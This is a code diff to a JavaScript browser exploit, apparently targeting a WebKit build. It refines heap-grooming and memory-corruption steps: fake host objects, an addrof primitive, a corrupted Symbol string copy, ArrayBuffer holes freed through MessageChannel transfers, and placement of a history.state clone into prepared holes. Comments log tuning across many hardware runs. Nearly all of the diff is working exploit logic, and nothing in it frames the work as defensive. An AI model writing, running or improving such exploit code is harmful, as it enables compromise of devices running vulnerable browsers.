@@ -105,7 +105,12 @@ const HX_MEM =
 
 const CARRIER_CAP = HX_MEM ? HX_MEM.slots : 12000000;
 
-let CARRIER_SLOTS = Math.min(CARRIER_CAP, (function(){try{var gs=new URLSearchParams(location.search).getAll("g");for(var i=0;i<gs.length;i++){var kv=gs[i].split(":");if(kv[0]==="slots"){var n=parseInt(kv[1],10);if(n>0)return n;}}return 400000;}catch(e){return 400000;}})());
+let CARRIER_SLOTS = Math.min(CARRIER_CAP, (function(){try{var gs=new URLSearchParams(location.search).getAll("g");for(var i=0;i<gs.length;i++){var kv=gs[i].split(":");if(kv[0]==="slots"){var n=parseInt(kv[1],10);if(n>0)return n;}}return 8700000;}catch(e){return 8700000;}})());
+// No-g default restored to the full proven groom capacity (slopkit uses a
+// 9,000,000-slot carrier and its own comment warns that a shrunken carrier
+// turns the corrupted Symbol copy into a bogus multi-megabyte string, and
+// that the safe retry then exhausts the WebProcess). 8,700,000 is this
+// host's hardware-tuned cap (launch.js asks for exactly this size).
 let CARRIER_BYTES = CARRIER_SLOTS * 8;
 
 const CARRIER_MAX = 8700000; 
@@ -213,7 +218,7 @@ globalThis.__CORE_MEM_INFO =
     profile: HX_MEM ? HX_MEM.name : null,
 
     
-    
+
     get slots() {
       return CARRIER_SLOTS;
     },
@@ -395,10 +400,11 @@ function allZero(bytes, start, end) {
 
 function uint32At(bytes, offset) {
   return (
-    bytes[offset] +
-    bytes[offset + 1] * 0x100 +
-    bytes[offset + 2] * 0x10000 +
-    bytes[offset + 3] * 0x1000000
+    (bytes[offset] |
+      (bytes[offset + 1] << 8) |
+      (bytes[offset + 2] << 16) |
+      (bytes[offset + 3] << 24)) >>>
+    0
   );
 }
 
@@ -740,6 +746,11 @@ function startAttempt() {
   );
   try {
     buildAndStoreGraph();
+
+    // run51: identity magic is written right after the graph is stored,
+    // before the carrier fill (slopkit startAttempt order).
+    for (let i = 0; i < 8; ++i)
+      rwView[IDENT_OFFSET + i] = identityMagic[i];
     prepareAddrof();
   } catch (error) {
     finishEarlySafeAttempt(
@@ -848,6 +859,15 @@ function buildFakeHost() {
 function buildAndStoreGraph() {
   referenceTarget = { marker: 0x51515151, kind: "serialized-reference" };
 
+  // run51: buildFakeHost() is back here (slopkit order). The fake-host
+  // cluster (rw buffer, fake host, textarea, probe holder) must be allocated
+  // BEFORE history.replaceState serializes outerGraph -- the SSV clone
+  // buffer is allocated by replaceState itself, and the relative placement
+  // of the host cluster vs the clone buffer is part of the proven groom.
+  // run33-run50 had this call moved into prepareAddrof(), which put the
+  // cluster AFTER the clone buffer on 14.04.
+  buildFakeHost();
+
   emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
   fillerGraph = new Array(0xfffd);
   let pos = 0;
@@ -875,11 +895,11 @@ function prepareAddrof() {
   };
 
   emit("ADDROF-PREP-BEGIN", `slots=${CARRIER_SLOTS}-bytes=${CARRIER_BYTES}`);
-  
-  
+
+  // run51: buildFakeHost() was moved back into buildAndStoreGraph() and the
+  // identity-magic write moved to startAttempt() -- both restore the exact
+  // slopkit allocation sequence this groom was proven with.
   for (let i = 0; i < CARRIER_SLOTS; i++) getterCarrier[i] = 0;
-  buildFakeHost();
-  for (let i = 0; i < 8; ++i) rwView[IDENT_OFFSET + i] = identityMagic[i];
   getterCarrier[0] = fakeHost;
   getterCarrier[1] = targetHolder;
   getterCarrier[2] = fakeHost;
@@ -900,8 +920,11 @@ function runAddrofCapture() {
     for (let i = 0; i < 16; i++)
       capturedWords[i] = capturedString.charCodeAt(7 + i);
 
-    
-    capturedString = null;
+    /* capturedString is deliberately NOT released here. The corrupted Symbol
+       copy is part of the exploit geometry: slopkit keeps it pinned through
+       the groom and the critical history.state load. Freeing it early hands
+       the deserialization buffer an unplanned 1.8+ MB hole and the clone
+       lands there instead of in the prepared butterfly holes. */
 
     captureState = 1;
   } catch (error) {
@@ -1280,17 +1303,58 @@ function runGroomAndLoad() {
     if (swCfg) emit("SWEEP-CONFIG",
       `idx=${sweepConfigIndex}-bfly=${hex(bflySz)}-early=${hex(earlySz)}-final=${hex(finalSz)}-pred=${hex(predSz)}`);
 
-    const channel = new MessageChannel();
-    // run50: close port2 (receiver) only — port1 must stay open so postMessage
-    // actually processes transferables. If port1 is closed, WebKit returns early
-    // before detaching buffers and backing stores are never freed.
-    channel.port2.close();
+    // run51: adaptive free ladder. WebKit's postMessage behaviour on closed
+    // ports differs between builds: the run38/run49 hardware runs showed the
+    // slopkit classic (close BOTH ports, then postMessage) silently drops
+    // the message on 14.04 -- nothing is detached, no holes exist when
+    // loadHistoryCritical() runs. run50 (close the receiver only) detaches.
+    // The ladder transfers with the preferred mechanism and VERIFIES the
+    // detach (byteLength -> 0 is synchronous per spec). On failure the
+    // buffers are still alive and transferable, so the next mechanism runs
+    // on a fresh MessageChannel until one detaches.
+    // g=free:0 starts at "both" (slopkit classic), g=free:1 at "rx"
+    // (default), g=free:2 at "after".
+    const FREE_MECHS = ["rx", "after", "both"];
+    const startMech =
+      _gOverride.free === 0 ? "both" : _gOverride.free === 2 ? "after" : "rx";
+
+    function transferDrop(items, tag) {
+      const startIdx = Math.max(0, FREE_MECHS.indexOf(startMech));
+      for (let m = 0; m < FREE_MECHS.length; ++m) {
+        const mech = FREE_MECHS[(startIdx + m) % FREE_MECHS.length];
+        const ch = new MessageChannel();
+        if (mech === "both") {
+          ch.port1.close();
+          ch.port2.close();
+          ch.port1.postMessage(0, items);
+        } else if (mech === "rx") {
+          // close the receiver only; port1 stays open so postMessage
+          // processes the transferables, and the message is dropped at
+          // routing because the destination port is closed.
+          ch.port2.close();
+          ch.port1.postMessage(0, items);
+        } else {
+          // postMessage while entangled, then close both ports so the
+          // queued message is discarded instead of delivered.
+          ch.port1.postMessage(0, items);
+          ch.port2.close();
+          ch.port1.close();
+        }
+        const detached = items.every((h) => h.byteLength === 0);
+        emit(
+          "FREE-MECH",
+          `${tag}-mech=${mech}-detached=${detached}-len0=${items[0].byteLength}`,
+        );
+        if (detached) return mech;
+      }
+      return "none";
+    }
 
     for (let i = 0; i < DRAIN_COUNT; ++i)
       keepAlive[keepIndex++] = buffer(DRAIN_SIZE);
 
     let slab = buffer(SLAB_SIZE);
-    channel.port1.postMessage(0, [slab]);
+    transferDrop([slab], "slab");
     slab = null;
 
     const butterflyHole1 = buffer(bflySz);
@@ -1312,21 +1376,22 @@ function runGroomAndLoad() {
 
     criticalBarrier(fakeAddress, targetAddress);
 
-    channel.port1.postMessage(0, [
-      butterflyHole1,
-      butterflyHole2,
-      earlyHole,
-      finalHole,
-    ]);
+    const usedMech = transferDrop(
+      [butterflyHole1, butterflyHole2, earlyHole, finalHole],
+      "holes",
+    );
     emit(
       "HOLES-STATUS",
-      `bfly1=${butterflyHole1.byteLength}/final=${finalHole.byteLength}/detached=${butterflyHole1.byteLength === 0}`,
+      `mech=${usedMech}` +
+        `-bfly1=${butterflyHole1.byteLength}/final=${finalHole.byteLength}` +
+        `/detached=${butterflyHole1.byteLength === 0}`,
     );
     loadHistoryCritical();
 
-    outerGraph = null;
-    fillerGraph = null;
-    try { history.replaceState(null, ""); } catch (e) {}
+    /* No cleanup here. slopkit leaves outerGraph, fillerGraph and
+       history.state untouched until the retry timer or the success path
+       clears them; clearing the SSV state while the corrupted clone is
+       still being inspected changes the retry geometry. */
   } catch (error) {
     try { clearPredecessor(); } catch {}
     retrySafe = true;
@@ -1429,18 +1494,13 @@ function beginComposition() {
     return;
   }
 
-  
-  capturedString = null;
-  capturedWords = null;
-  preparedSymbolObject = null;
-  leakedScope = null;
-  getterCarrier = null;
-
-  try {
-    if (typeof globalThis.gc === "function") {
-      globalThis.gc();
-    }
-  } catch (e) {}
+  /* Nothing is released and no gc() is forced here. slopkit keeps the
+     carrier array, the corrupted copy, the symbol, the scope and the
+     getter pinned through runGroomAndLoad() so the history.state clone
+     can only land in the prepared holes; dropping them before the groom
+     frees a ~69 MB contiguous region right at the moment the clone buffer
+     is allocated, which reshapes the entire reclaim geometry. These are
+     released in releaseAttemptAllocations() on the safe-retry path only. */
 
   hostAddress = a0;
   targetAddress = b0;
